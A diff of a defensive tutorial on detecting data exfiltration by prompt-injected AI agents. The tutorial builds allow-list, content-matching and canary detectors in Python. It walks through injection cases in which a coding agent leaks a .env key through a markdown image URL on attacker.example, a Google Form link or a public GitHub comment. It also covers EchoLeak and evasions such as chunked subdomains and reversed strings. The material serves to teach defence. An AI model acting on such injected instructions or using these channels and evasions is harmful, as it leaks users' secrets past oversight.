@@ -1,6 +1,6 @@
 # Data Exfiltration Paths
 
-> Data leaves through more doors than "send_email": an image the UI renders, a URL the agent fetches, a calendar title, a public comment. Watch the destination, watch the content, and plant a fake secret that should never move. Each catches leaks the others miss, and together they still miss some.
+> Data leaves through more doors than `send_email`: an image the UI renders, a URL the agent fetches, a calendar title, a public comment. In this lesson you build three detectors: one watches the destination, one watches the content, and one watches for a planted fake secret. Each catches leaks the others miss, and together they still miss some.
 
 **Type:** Build
 **Languages:** Python 3.10+ (stdlib only)
@@ -16,9 +16,13 @@
 
 ## The Problem
 
-Your coding agent reads `.env` while debugging a config issue. Later in the same session it reads a GitHub issue with an injection in it. You've blocked `send_email` to external addresses, so you feel fine.
+Your coding agent reads `.env` while debugging a config issue. Later in the same session it reads a GitHub issue that contains an injection. You've blocked `send_email` to external addresses, so you feel safe.
 
-The injection doesn't ask for email. It asks the agent to "add a status badge" to its reply: `![status](https://attacker.example/s.png?k=sk-live-...)`. The chat UI renders it, the browser fetches the image, and the key is in the attacker's access log. Or it asks the agent to "verify" something by opening a Google Form URL with the key in the query string, and `google.com` is on your allow-list. Or it posts a "debug comment" on a public issue on `github.com`, which your agent is allowed to talk to.
+The injection doesn't ask for email. It uses one of these instead:
+
+1. **A status badge.** It asks the agent to add `![status](https://attacker.example/s.png?k=sk-live-...)` to its reply. The chat UI renders it, the browser fetches the image, and the key lands in the attacker's access log.
+2. **A "verification" link.** It asks the agent to open a Google Form URL with the key in the query string. `google.com` is on your allow-list.
+3. **A debug comment.** It asks the agent to post on a public issue on `github.com`, which your agent is allowed to talk to.
 
 Every one of these uses a channel you allowed for good reasons.
 
@@ -42,9 +46,12 @@ Every one of these uses a channel you allowed for good reasons.
 |----------|------|---------|--------|
 | **Destination allow-list** | Is this host or email domain one we expect? | Anything to unknown hosts, however encoded | Allowed hosts where anyone can post (Forms, GitHub, Slack webhooks) |
 | **Content matching** | Does this payload contain a secret we saw this session? | Secrets to any destination, also URL/base64/hex encoded | Transformations you didn't decode; chunks shorter than the match window |
-| **Canary tokens** | Did a planted fake secret move? | Any leak of the canary, with near-zero false positives | Leaks of everything else; it's an alarm, not a lock |
+| **Canary tokens** | Did a planted fake secret move? | Any leak of the canary, with near-zero false positives | Leaks of everything else. It's an alarm, not a lock |
 
-None is enough alone. The real fix is upstream (Lesson 1): don't put secrets and untrusted content in the same session, and use credentials the model never sees (Lesson 8).
+None of them is enough alone. The real fix is upstream:
+
+- Don't put secrets and untrusted content in the same session (Lesson 1).
+- Use credentials the model never sees (Lesson 8).
 
 ## Build It
 
@@ -55,7 +62,7 @@ python3 main.py
 
 ### Step 1: normalise everything that leaves
 
-Tool calls and rendered output both become an `Outbound(channel, dest, payload)`. A markdown image in the final answer is outbound exactly like a `fetch_url` call.
+Tool calls and rendered output both become an `Outbound(channel, dest, payload)`. A markdown image in the final answer is outbound exactly like a `fetch_url` call. One shape means one set of detectors covers every channel.
 
 ### Step 2: destination allow-list
 
@@ -66,7 +73,7 @@ def destination_ok(self, o: Outbound) -> bool:
     return any(o.dest == h or o.dest.endswith("." + h) for h in self.allow_hosts)
 ```
 
-`endswith("." + h)` allows `docs.google.com` and rejects `google.com.attacker.example`. A plain `h in dest` check gets that wrong.
+The `endswith("." + h)` part matters. It allows `docs.google.com` and rejects `google.com.attacker.example`. A plain `h in dest` check gets that wrong.
 
 ### Step 3: remember secrets as you see them
 
@@ -76,7 +83,7 @@ def observe_private(self, text: str) -> None:
         self.secrets.append(norm(value))
 ```
 
-Every private tool result passes through the monitor. Here it records `KEY=value` pairs; a real one would use a secret scanner's patterns (Lesson 8).
+Every private tool result passes through the monitor. Here it records `KEY=value` pairs. A real one would use a secret scanner's patterns (Lesson 8).
 
 ### Step 4: match fragments, after decoding
 
@@ -90,7 +97,7 @@ def contains(self, o: Outbound, values: list[str]) -> bool:
     return False
 ```
 
-Any 10-character run of the secret is enough, after URL-decoding and trying base64 and hex on every long token.
+Any 10-character run of the secret is enough. Before comparing, the code URL-decodes the payload and tries base64 and hex on every long token.
 
 ### Step 5: plant a canary
 
@@ -119,10 +126,14 @@ legitimate egress               destination      content       canary   any
   -> 0/4 flagged
 ```
 
-- **Chunked subdomains** sends six characters per request. Each chunk is shorter than the match window, so content matching misses it. The allow-list catches it.
-- **Allowed host, attacker form** goes to `docs.google.com`, which is allowed. Only content matching catches it.
-- **Public issue comment** goes to GitHub, also allowed. It leaks the canary, so two detectors fire.
-- **Reversed, to allowed host** gets through all three. Any transformation you didn't think of (reversal, a cipher, one character per comment) beats content matching, and the destination is allowed. That's why the real fix is upstream.
+Read the interesting rows:
+
+- **Chunked subdomains.** The attacker sends six characters per request. Each chunk is shorter than the match window, so content matching misses it. The allow-list catches it.
+- **Allowed host, attacker form.** The request goes to `docs.google.com`, which is allowed. Only content matching catches it.
+- **Public issue comment.** It goes to GitHub, also allowed. It leaks the canary, so two detectors fire.
+- **Reversed, to allowed host.** This one gets through all three detectors. Any transformation you didn't think of (reversal, a cipher, one character per comment) beats content matching, and the destination is allowed. That's why the real fix is upstream.
+
+The legitimate set matters too: 0 of 4 flagged means the detectors don't get in the way of normal work.
 
 ### Run the tests
 
@@ -141,11 +152,15 @@ python3 -m unittest -v
 | Canarytokens.org, AWS canary keys | Fake credentials that alert when used |
 | DLP products | Content matching at scale, with the same false-positive trade-off |
 
-The EchoLeak vulnerability in Microsoft 365 Copilot (CVE-2025-32711) combined two rows of the channel table: an injected email made Copilot output an image URL on a domain the Content Security Policy allowed, and the data left with no click.
+A real case: the EchoLeak vulnerability in Microsoft 365 Copilot (CVE-2025-32711) combined two rows of the channel table. An injected email made Copilot output an image URL on a domain the Content Security Policy allowed, and the data left with no click.
 
 ## Ship It
 
-`outputs/skill-exfiltration-audit.md` is a skill for auditing an agent's egress: list every channel (including the UI), check each against the three detectors, and write the attempts table for your own agent.
+`outputs/skill-exfiltration-audit.md` is a skill for auditing an agent's egress. It does three things:
+
+1. Lists every channel, including the UI.
+2. Checks each channel against the three detectors.
+3. Writes the attempts table for your own agent.
 
 ## Exercises
 
